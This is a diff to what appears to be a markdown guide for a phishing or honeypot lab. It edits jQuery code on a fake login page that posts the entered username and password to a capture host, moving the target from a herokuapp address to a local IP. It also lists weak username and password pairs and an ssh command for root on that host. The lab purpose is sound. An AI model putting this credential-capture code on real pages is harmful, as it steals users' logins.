@@ -54,9 +54,9 @@ Can have all of the login attempts logged at https://phony-capture.herokuapp.com
               username: $("#username").val(),
               password: $("#password").val()
            };
-           alert("Just posted username: " + data.username + " password: " + data.password);
-           $.post("https://phony-capture.herokuapp.com/", data, function(posted_data , status){
-                
+           //alert("Just posted username: " + data.username + " password: " + data.password);
+           $.post("http://172.17.42.1:5001", data, function(posted_data , status){
+
            });
         });
     });
@@ -94,7 +94,6 @@ VBoxManage --nologo guestproperty get "Ubuntu 15 Clean" /VirtualBox/GuestInfo/Ne
 hero
 zer02her0
 ```
-
 ```
 nerdy
 l33t
@@ -114,6 +113,11 @@ l33t
 root
 b!gb0ss
 ```
+
+```
+ssh -p 5002 root@172.17.42.1
+```
+
 
 ### FTP
 ```
